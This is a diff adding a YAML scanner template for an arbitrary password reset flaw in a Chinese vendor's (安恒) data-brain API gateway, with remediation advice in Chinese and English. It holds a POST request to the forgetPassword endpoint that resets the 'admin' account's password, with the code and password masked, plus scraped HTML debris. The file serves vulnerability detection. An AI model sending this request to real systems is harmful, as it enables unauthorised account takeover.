@@ -1,0 +1,95 @@
+Id:
+VulnIde: 'vuln-Tss-4617'
+Name: '安恒数据大脑API网关任意密码重置漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/q/common-permission/public/users/forgetPassword'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:89.0) Gecko/20100101 Firefox/89.0
+      Content-type: application/json
+    PostData: |-
+      {"code":XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX,"rememberMe":false,"use
+      rname":"admin","password":"XXXXXXXXXXXXXXXXXXXXXXXXXX"}%3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      success
+      成功
+      reset
+      修改成功
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-640'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】安恒数据大脑API网关任意密码重置漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E %3Cpre class="brush:bash;toolbar:false"%3E//此处重置的密码为：p@ssw0rd
+  POST /q/common-permission/public/users/forgetPassword HTTP/1.1 
+  Host: XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:89.0) Gecko/20100101 Firefox/89.0
+  Accept-Language: en-US,en;q=0.5
+  Content-type: application/json
+  Accept-Encoding: gzip, deflate
+  Connection: close
+  Upgrade-Insecure-Requests: 1
+  Content-Length: 104
+  {"code":XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX,"rememberMe":false,"use
+  rname":"admin","password":"XXXXXXXXXXXXXXXXXXXXXXXXXX"}%3C/pre%3E
+  
+  【判定依据】业务操作返回成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-4999）
+Solution: |-
+  关键业务操作增加服务端二次校验与风控，验证码/限流防自动化利用。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=104999
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 安恒数据大脑API网关任意密码重置漏洞
+    Description: |
+      【语料描述】安恒数据大脑API网关任意密码重置漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E %3Cpre class="brush:bash;toolbar:false"%3E//此处重置的密码为：p@ssw0rd
+      POST /q/common-permission/public/users/forgetPassword HTTP/1.1 
+      Host: XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:89.0) Gecko/20100101 Firefox/89.0
+      Accept-Language: en-US,en;q=0.5
+      Content-type: application/json
+      Accept-Encoding: gzip, deflate
+      Connection: close
+      Upgrade-Insecure-Requests: 1
+      Content-Length: 104
+      {"code":XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX,"rememberMe":false,"use
+      rname":"admin","password":"XXXXXXXXXXXXXXXXXXXXXXXXXX"}%3C/pre%3E
+      
+      【判定依据】业务操作返回成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-4999）
+    Solution: |
+      关键业务操作增加服务端二次校验与风控，验证码/限流防自动化利用。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Business Logic Vulnerability (xsssql aid-4999)
+    Description: |
+      [Corpus] Business Logic Vulnerability in the component described by the article (aid-4999). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Add server-side revalidation and risk control to critical operations; use CAPTCHA/rate limiting against automation.
+    AffectedProducts: ""
